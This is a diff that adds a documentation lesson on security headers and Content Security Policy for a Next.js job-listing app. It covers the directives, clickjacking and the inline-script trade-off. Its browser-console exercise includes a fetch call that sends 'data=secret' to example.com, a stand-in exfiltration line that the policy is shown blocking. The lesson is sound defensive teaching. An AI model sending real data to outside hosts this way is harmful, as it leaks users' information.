@@ -1,0 +1,94 @@
+---
+title: Security headers
+description: A few lines that tell the browser what our pages may do.
+sidebar:
+  order: 6
+---
+
+import Code from "../../../components/Code.astro";
+import Diagram from "../../../components/Diagram.astro";
+import LessonDone from "../../../components/LessonDone.astro";
+
+A security header is a rule that the server sends along, and the browser enforces it.
+
+<Diagram
+  code={`flowchart TB
+  P[Our page]:::web --> B{Browser asks<br/>the rules}:::web
+  B -->|our own script| Y[Runs]:::web
+  B -->|script of<br/>another site| N[Blocked]:::ext
+  B -->|sends data to<br/>another site| M[Blocked]:::ext`}
+  caption="If a strange script gets into a page, it still cannot send your data away."
+/>
+
+## What it is
+**XSS** (cross-site scripting) means that somebody else's code runs in our page. A **Content Security Policy**, or CSP, is a list of sources that the browser may use for scripts, pictures, connections and frames. Everything else is blocked.
+
+## Why this project uses it
+We show texts of job listings that companies wrote. We clean them, but a cleaner can have a hole. The policy is the second wall: a script that slips through cannot load more code or send data to another server.
+
+The simpler option was to trust the cleaner alone.
+
+## How it works
+- `default-src 'self'`: everything must come from our own address.
+- `connect-src 'self'`: the page may talk only to us.
+- `frame-ancestors 'none'`: no other site may show our pages in a frame. Otherwise it could lay its own buttons over ours, which is called **clickjacking**.
+- `base-uri` and `form-action`: nobody can redirect our links and forms.
+- `X-Content-Type-Options: nosniff`: the browser does not guess the type of a file. A text stays a text.
+- `Strict-Transport-Security`: the browser uses HTTPS from now on, even when a link says `http`. Vercel adds it to the web app by itself, and our API sends its own, for a year.
+
+There is one weak spot, and it should be named. Next.js starts a page with small scripts inside the HTML, so our policy must allow inline scripts. A stricter way gives each script a random number, a **nonce**. Then every page must be built for every visit, and our public pages could no longer be kept ready. Connections to other sites are blocked either way.
+
+The API has its own policy, and it is stricter: it sends data and never a page, so it allows nothing.
+
+## In our code
+<Code file="apps/web/next.config.ts" region="csp" lang="ts" />
+
+## Try it yourself
+With the app running, read the headers:
+
+```sh
+curl -sI http://localhost:3100/privacy | grep -iE "content-security|nosniff|referrer|permissions"
+```
+
+```text
+Content-Security-Policy: default-src 'self'; script-src 'self' 'unsafe-inline' 'unsafe-eval'; style-src 'self' 'unsafe-inline'; img-src 'self' data:; font-src 'self'; connect-src 'self'; object-src 'none'; base-uri 'self'; form-action 'self'; frame-ancestors 'none'
+X-Content-Type-Options: nosniff
+Referrer-Policy: strict-origin-when-cross-origin
+Permissions-Policy: camera=(), microphone=(), geolocation=()
+```
+
+`unsafe-eval` is there only in development, for live reload.
+
+Then open any page, press F12, choose "Console" and try to send something away:
+
+```js
+fetch("https://example.com/?data=secret")
+```
+
+```text
+Connecting to 'https://example.com/?data=secret' violates the following Content Security Policy directive: "connect-src 'self'". The action has been blocked.
+Fetch API cannot load https://example.com/?data=secret. Refused to connect because it violates the document's Content Security Policy.
+TypeError: Failed to fetch
+```
+
+## Common mistakes
+- Copying a policy from somewhere and adding `*` until the errors stop. Then it protects nothing.
+- Leaving the policy off in development. The errors then appear on the day of the release. Ours is the same, except for what live reload needs.
+- Trusting only the headers. They limit the damage. Cleaning the texts prevents it.
+
+## When not to use it
+There is no site that should go without them. Only the strictness differs: a site with advertising or a chat of another company must open some sources, and each one is a risk.
+
+## Interview questions
+**What does a CSP protect against, and what not?** It limits what foreign code can do in a page: load more code, send data, show frames. It does not repair the hole through which the code came.
+
+**Why do you allow inline scripts?** The framework needs them for its start. The alternative is a nonce per visit, which makes every page dynamic. We accept it because texts from outside are cleaned and connections to other sites are blocked.
+
+**What is clickjacking?** A strange page shows ours in an invisible frame, and you click on something you do not see. `frame-ancestors 'none'` forbids the frame.
+
+## Official docs
+- [MDN: Content Security Policy](https://developer.mozilla.org/en-US/docs/Web/HTTP/Guides/CSP)
+- [Next.js: Content Security Policy](https://nextjs.org/docs/app/guides/content-security-policy)
+- [OWASP: HTTP headers](https://cheatsheetseries.owasp.org/cheatsheets/HTTP_Headers_Cheat_Sheet.html)
+
+<LessonDone />
